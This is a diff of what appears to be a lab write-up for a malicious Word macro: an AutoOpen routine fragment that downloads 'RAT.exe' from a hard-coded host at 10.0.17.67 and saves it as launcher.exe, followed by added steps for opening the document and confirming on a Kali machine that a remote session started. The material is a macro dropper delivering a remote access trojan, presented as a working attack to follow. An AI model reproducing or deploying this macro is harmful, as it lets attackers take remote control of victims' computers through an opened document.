@@ -50,7 +50,7 @@ Sub AutoOpen()
     ' --- CONFIGURATION ---
     ' REPLACE THIS WITH YOUR ACTUAL IP ADDRESS AND RAT NAME
     strURL = "http://10.0.17.67:80/RAT.exe"
-    strPath = Environ("USERPROFILE") & "\Documents\launcher.exe"
+    strPath = Environ("USERPROFILE") & "\Desktop\launcher.exe"
     ' ---------------------
 
     
@@ -86,9 +86,26 @@ Sub AutoOpen()
     
     Exit Sub
 
-ErrHandler:
-    MsgBox "ERROR " & Err.Number & ": " & Err.Description, vbCritical
-End Sub
+
+**Verification**
+
+
+Open the document:
+
+<img width="1095" height="671" alt="image" src="https://github.com/user-attachments/assets/7387f449-24a4-46b5-ac4d-e3f154fa96fd" />
+
+
+
+There should be no errors here.
+
+<img width="1080" height="777" alt="image" src="https://github.com/user-attachments/assets/d46bd37e-2690-48d5-b11e-0eadffed82b8" />
+
+
+Once done, return to the Kali Machine. Verify a session had started. Run `id` for even more confirmation.
+
+<img width="1030" height="199" alt="image" src="https://github.com/user-attachments/assets/c472e56d-f4c4-433e-8a28-ae9433bb98ef" />
+
+
 
 
 
